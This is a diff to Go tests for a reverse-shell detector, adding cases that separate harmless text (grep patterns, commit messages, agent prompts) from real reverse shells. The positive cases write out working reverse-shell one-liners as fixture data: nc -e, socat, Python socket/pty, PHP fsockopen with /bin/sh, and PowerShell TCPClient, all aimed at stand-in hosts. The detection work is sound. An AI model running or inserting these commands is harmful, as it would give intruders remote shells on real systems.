@@ -280,6 +280,63 @@ func TestDetectReverseShells(t *testing.T) {
 			},
 			wantCount: 5,
 		},
+		// Strong patterns in another program's arguments are text: a search
+		// pattern, a commit message, an agent prompt, a script's arguments or
+		// an interpreter option's value.
+		{name: "grep for bash -i", processes: []Process{{PID: 1, User: "1000", Command: `grep -rn bash -i .`}}, wantCount: 0},
+		{name: "rg for socket.socket", processes: []Process{{PID: 1, User: "1000", Command: `rg -n socket.socket src/`}}, wantCount: 0},
+		{name: "grep for fsockopen and System.Net.Sockets", processes: []Process{{PID: 1, User: "1000", Command: `grep -rnE fsockopen|System.Net.Sockets docs/`}}, wantCount: 0},
+		{name: "commit message with reverse-shell commands", processes: []Process{{PID: 1, User: "1000", Command: `git commit -m detect bash -i, nc -e /bin/sh 10.0.0.1 4444 and socat tcp:10.0.0.1:4444 exec:sh`, Name: "git"}}, wantCount: 0},
+		{name: "agent prompt with reverse-shell commands", processes: []Process{{PID: 1, User: "1000", Command: `claude -p explain why perl -MIO -e and ruby -rsocket count as bash -i over tcp`, Name: "claude"}}, wantCount: 0},
+		{name: "agent shell wrapper running grep for bash -i", processes: []Process{{PID: 1, User: "1000", Command: `/bin/bash -c -l source /tmp/snap.sh && eval 'grep -rn "bash -i" .' < /dev/null && pwd -P >| /tmp/cwd`, Name: "bash"}}, wantCount: 0},
+		{name: "shell wrapper committing a message with nc -e", processes: []Process{{PID: 1, User: "1000", Command: `bash -lc git commit -m "flag nc -e and socket.socket"`, Name: "bash"}}, wantCount: 0},
+		{name: "python script given a pattern argument", processes: []Process{{PID: 1, User: "1000", Command: `python3 tools/scan.py --pattern socket.socket`, Name: "python3"}}, wantCount: 0},
+		{name: "python script given a -c argument", processes: []Process{{PID: 1, User: "1000", Command: `python3 scan.py -c socket.socket`, Name: "python3"}}, wantCount: 0},
+		{name: "perl script given a -e argument", processes: []Process{{PID: 1, User: "1000", Command: `perl x.pl -e fsockopen`, Name: "perl"}}, wantCount: 0},
+		{name: "python module given a -c argument", processes: []Process{{PID: 1, User: "1000", Command: `python3 -m pytest -c socket.socket`, Name: "python3"}}, wantCount: 0},
+		{name: "python -m with a glued module name", processes: []Process{{PID: 1, User: "1000", Command: `python3 -mcProfile tool.py socket.socket`, Name: "python3"}}, wantCount: 0},
+		{name: "python -W with a glued value", processes: []Process{{PID: 1, User: "1000", Command: `python3 -Wignore::DeprecationWarning tool.py socket.socket`, Name: "python3"}}, wantCount: 0},
+		{name: "busybox grep -c with a pattern", processes: []Process{{PID: 1, User: "1000", Command: `grep -c bash -i notes.txt`, Name: "busybox"}}, wantCount: 0},
+		{name: "php -f with a glued script path", processes: []Process{{PID: 1, User: "1000", Command: `php -fRun.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -F with a glued file", processes: []Process{{PID: 1, User: "1000", Command: `php -FRun.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -S with a glued address", processes: []Process{{PID: 1, User: "1000", Command: `php -SEdge.local:8080 router.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -t with a glued docroot", processes: []Process{{PID: 1, User: "1000", Command: `php -S 0:8080 -tRelease router.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -c with a glued ini path", processes: []Process{{PID: 1, User: "1000", Command: `php -cRelease.ini tool.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -d with a glued setting", processes: []Process{{PID: 1, User: "1000", Command: `php -dError_reporting=0 tool.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "php -z with a glued extension", processes: []Process{{PID: 1, User: "1000", Command: `php -zBuild.so tool.php fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "ruby -I with a glued path", processes: []Process{{PID: 1, User: "1000", Command: `ruby -Ilibexec tool.rb fsockopen`, Name: "ruby"}}, wantCount: 0},
+		{name: "ruby -C with a glued directory", processes: []Process{{PID: 1, User: "1000", Command: `ruby -Cweb tool.rb fsockopen`, Name: "ruby"}}, wantCount: 0},
+		{name: "ruby -E with a glued encoding", processes: []Process{{PID: 1, User: "1000", Command: `ruby -Eeuc-jp tool.rb bash -i`, Name: "ruby"}}, wantCount: 0},
+		{name: "ruby -r with a glued library", processes: []Process{{PID: 1, User: "1000", Command: `ruby -rset tool.rb fsockopen`, Name: "ruby"}}, wantCount: 0},
+		{name: "php -f script given a -r argument", processes: []Process{{PID: 1, User: "1000", Command: `php -f tool.php -- -r fsockopen`, Name: "php"}}, wantCount: 0},
+		{name: "python script after a long option with a value", processes: []Process{{PID: 1, User: "1000", Command: `python3 --check-hash-based-pycs never tool.py socket.socket`, Name: "python3"}}, wantCount: 0},
+		// Real forms fire, also inside a shell payload, through busybox, after
+		// interpreter options or with an argv[0] that doesn't name the program.
+		{name: "interactive bash in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c nohup bash -i >& /dev/null &`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `sh -c exec nc -e /bin/sh evilhost 4444`, Name: "sh"}}, wantCount: 1},
+		{name: "python reverse shell in an eval'd payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c eval 'python3 -c "import pty,socket;s=socket.socket()"'`, Name: "bash"}}, wantCount: 1},
+		{name: "env-wrapped socat in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `sh -c X=1 env -i socat OPENSSL:attacker:443 SYSTEM:sh`, Name: "sh"}}, wantCount: 1},
+		{name: "python -c after an option with a value", processes: []Process{{PID: 1, User: "1000", Command: `python3 -W ignore -c import socket;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "upper-case program path", processes: []Process{{PID: 1, User: "1000", Command: `/BIN/BASH -i`, Name: "BASH"}}, wantCount: 1},
+		{name: "interactive shell with a spoofed argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `worker -i`, Name: "bash"}}, wantCount: 1},
+		{name: "python with a spoofed argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `worker -c import socket;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "nc -e in a bash -lc payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -lc nc -e /bin/sh evilhost 4444`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e after a shell -o option", processes: []Process{{PID: 1, User: "1000", Command: `bash -o pipefail -c nc -e /bin/sh evilhost 4444`, Name: "bash"}}, wantCount: 1},
+		{name: "python with a spoofed argv[0] after -X", processes: []Process{{PID: 1, User: "1000", Command: `worker -X dev -c import pty;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "versioned python reverse shell", processes: []Process{{PID: 1, User: "1000", Command: `python3.12 -c import pty;s=socket.socket()`, Name: "python3.12"}}, wantCount: 1},
+		{name: "versioned php reverse shell", processes: []Process{{PID: 1, User: "1000", Command: `php8.3 -r $s=fsockopen("evilhost",4444);`, Name: "php8.3"}}, wantCount: 1},
+		{name: "python -c after -X with a value", processes: []Process{{PID: 1, User: "1000", Command: `python3 -X dev -c import socket;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "perl -e after -I with a value", processes: []Process{{PID: 1, User: "1000", Command: `perl -I lib -e use IO::Socket; fsockopen`, Name: "perl"}}, wantCount: 1},
+		{name: "perl -le cluster", processes: []Process{{PID: 1, User: "1000", Command: `perl -le fsockopen`, Name: "perl"}}, wantCount: 1},
+		{name: "busybox nc -e", processes: []Process{{PID: 1, User: "1000", Command: `busybox nc -e /bin/sh evilhost 4444`, Name: "busybox"}}, wantCount: 1},
+		{name: "busybox sh -i", processes: []Process{{PID: 1, User: "1000", Command: `busybox sh -i`, Name: "busybox"}}, wantCount: 1},
+		{name: "busybox applet named by argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `nc -e /bin/sh evilhost 4444`, Name: "busybox"}}, wantCount: 1},
+		{name: "busybox shell named by argv[0] running nc -e", processes: []Process{{PID: 1, User: "1000", Command: `sh -c nc -e /bin/sh 10.0.0.1 4444`, Name: "busybox"}}, wantCount: 1},
+		{name: "php -B begin code", processes: []Process{{PID: 1, User: "1000", Command: `php -B $s=fsockopen("evilhost",4444);exec("/bin/sh -i <&3 >&3"); -R 1;`, Name: "php"}}, wantCount: 1},
+		{name: "php -E end code", processes: []Process{{PID: 1, User: "1000", Command: `php -E $s=fsockopen("evilhost",4444);`, Name: "php"}}, wantCount: 1},
+		{name: "python -c after a long option with a value", processes: []Process{{PID: 1, User: "1000", Command: `python3 --check-hash-based-pycs never -c import pty;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "pwsh with a spoofed argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `worker -c $c=New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444)`, Name: "pwsh"}}, wantCount: 1},
+		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
 		{
 			name: "powershell TCP reverse shell stays detected",
 			processes: []Process{
@@ -335,6 +392,8 @@ func TestReverseShellOneLinerPolicy(t *testing.T) {
 	// The knob must NEVER downgrade this: the strong class wins over the
 	// co-occurring one-liner match (code-review #842).
 	mixedCmd := `python3 -c import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444))`
+	// php -R matches the `php -r` one-liner head and carries fsockopen.
+	phpLineCmd := `php -R $s=fsockopen("evilhost",4444);exec("/bin/sh -i <&3 >&3");`
 
 	tests := []struct {
 		policy       string
@@ -377,13 +436,15 @@ func TestReverseShellOneLinerPolicy(t *testing.T) {
 			// A one-liner that also carries a strong indicator must stay CRITICAL
 			// under EVERY policy — the knob must not open a blind spot for a real
 			// reverse shell that happens to invoke an interpreter.
-			mixed := reverseShellThreats(d.Analyze(snapshotWith(mixedCmd)))
-			if len(mixed) != 1 || mixed[0].Level != ThreatLevelCritical {
-				t.Errorf("policy %q: one-liner carrying socket.socket must stay CRITICAL, got %+v", tt.policy, mixed)
-			}
-			if len(mixed) == 1 && mixed[0].Evidence.Process.Class != ReverseShellClassStrong {
-				t.Errorf("policy %q: mixed command should be classified STRONG, got class %q",
-					tt.policy, mixed[0].Evidence.Process.Class)
+			for _, cmd := range []string{mixedCmd, phpLineCmd} {
+				mixed := reverseShellThreats(d.Analyze(snapshotWith(cmd)))
+				if len(mixed) != 1 || mixed[0].Level != ThreatLevelCritical {
+					t.Errorf("policy %q: one-liner carrying a strong indicator must stay CRITICAL, got %+v", tt.policy, mixed)
+				}
+				if len(mixed) == 1 && mixed[0].Evidence.Process.Class != ReverseShellClassStrong {
+					t.Errorf("policy %q: %q should be classified STRONG, got class %q",
+						tt.policy, cmd, mixed[0].Evidence.Process.Class)
+				}
 			}
 		})
 	}
